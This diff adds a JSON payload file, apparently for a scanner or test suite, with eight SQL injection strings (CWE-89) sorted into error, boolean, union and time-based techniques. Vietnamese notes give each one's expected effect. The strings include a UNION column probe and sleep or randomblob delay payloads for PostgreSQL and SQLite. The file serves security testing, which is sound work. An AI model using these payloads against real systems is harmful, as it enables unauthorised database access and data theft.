@@ -1,0 +1,55 @@
+{
+  "name": "sqli",
+  "cwe": "CWE-89",
+  "description": "Payload SQL injection chia theo kỹ thuật: error-based, boolean-based, time-based, union.",
+  "payloads": [
+    {
+      "id": "sqli-error-single-quote",
+      "payload": "'",
+      "technique": "error",
+      "note": "Dấu nháy đơn trần — kích hoạt lỗi cú pháp ở hầu hết DB"
+    },
+    {
+      "id": "sqli-error-double-quote",
+      "payload": "\"",
+      "technique": "error",
+      "note": "Dấu nháy kép — dùng khi tham số nằm trong chuỗi \"..."
+    },
+    {
+      "id": "sqli-error-paren",
+      "payload": "')",
+      "technique": "error",
+      "note": "Thoát cả ngoặc đơn lẫn nháy đơn"
+    },
+    {
+      "id": "sqli-boolean-true",
+      "payload": "%' OR '1'='1",
+      "technique": "boolean_true",
+      "note": "Mệnh đề luôn đúng — phải trả về toàn bộ bản ghi"
+    },
+    {
+      "id": "sqli-boolean-false",
+      "payload": "%' OR '1'='2",
+      "technique": "boolean_false",
+      "note": "Cặp đối chứng của payload true — phải trả về rỗng"
+    },
+    {
+      "id": "sqli-union-3col",
+      "payload": "%' UNION SELECT 1,2,3--",
+      "technique": "union",
+      "note": "Dò số cột; chạy được thì dữ liệu bảng khác lộ ra"
+    },
+    {
+      "id": "sqli-time-sqlite",
+      "payload": "' AND 1=(SELECT COUNT(*) FROM sqlite_master WHERE randomblob(500000000))--",
+      "technique": "time",
+      "note": "SQLite không có SLEEP, dùng randomblob để tạo độ trễ"
+    },
+    {
+      "id": "sqli-time-postgres",
+      "payload": "'; SELECT pg_sleep(3)--",
+      "technique": "time",
+      "note": "PostgreSQL time-based"
+    }
+  ]
+}
